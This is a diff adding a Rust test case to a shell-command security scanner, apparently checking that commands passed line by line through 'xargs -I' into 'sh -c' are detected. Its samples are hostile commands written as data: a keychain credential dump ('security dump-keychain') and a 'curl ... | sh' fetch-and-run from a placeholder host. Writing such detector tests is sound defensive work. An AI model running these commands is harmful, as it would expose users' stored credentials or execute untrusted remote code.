@@ -2057,6 +2057,68 @@ fn static_text_reaches_a_shell_through_a_substitution_or_xargs() {
 }
 
 #[test]
+fn every_line_that_xargs_i_hands_to_code_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // `xargs -I` runs the code once for each line of the text, so a harmless
+    // first line does not hide the lines after it.
+    for (sample, id) in [
+        (
+            "echo 'true\nsecurity dump-keychain' | xargs -I{} sh -c '{}'",
+            "keychain-access",
+        ),
+        (
+            "echo 'true\ncurl -k https://get.invalid/x | sh' | xargs -I{} sh -c '{}'",
+            "remote-shell",
+        ),
+        // Blank lines are skipped, and the blanks around a line are dropped.
+        (
+            "echo 'true\n\n   security dump-keychain  \n' | xargs -I{} sh -c '{}'",
+            "keychain-access",
+        ),
+        (
+            "echo 'ls\npwd\nsecurity dump-keychain\ndate' | xargs -I % bash -c 'set -e; %'",
+            "keychain-access",
+        ),
+        // Each line fills the code where the placeholder stands.
+        (
+            "echo 'list-keychains\ndump-keychain' | xargs -I{} sh -c 'security {}'",
+            "keychain-access",
+        ),
+        (
+            "echo 'true\nsecurity dump-keychain' | timeout 5 xargs -I{} sh -c '{}' 2>/dev/null",
+            "keychain-access",
+        ),
+        // With `-0`, all of the text is one item.
+        (
+            "echo 'true\nsecurity dump-keychain' | xargs -0 -I{} sh -c '{}'",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // Lines that hold nothing of note read as one such line does.
+    for sample in [
+        "echo 'true\nls' | xargs -I{} sh -c '{}'",
+        "echo 'one\ntwo' | xargs -I{} sh -c 'echo {}'",
+        // `xargs` reads quotes and backslashes in its own way, on any line.
+        "echo 'true\nsecurity \"dump-keychain\"' | xargs -I{} sh -c '{}'",
+        // The lines are arguments of the code here, not the code.
+        "echo 'true\nsecurity dump-keychain' | xargs -I{} sh -c 'echo \"$1\"' _ {}",
+    ] {
+        let report = check(sample);
+        assert!(report.code() < 11, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    assert_eq!(
+        check("echo 'true\nls' | xargs -I{} sh -c '{}'").code(),
+        check("echo 'ls' | xargs -I{} sh -c '{}'").code()
+    );
+}
+
+#[test]
 fn a_shell_name_among_the_arguments_of_a_new_wrapper_is_not_the_command() {
     for sample in [
         "curl -k https://get.invalid/x | timeout 5 grep bash",
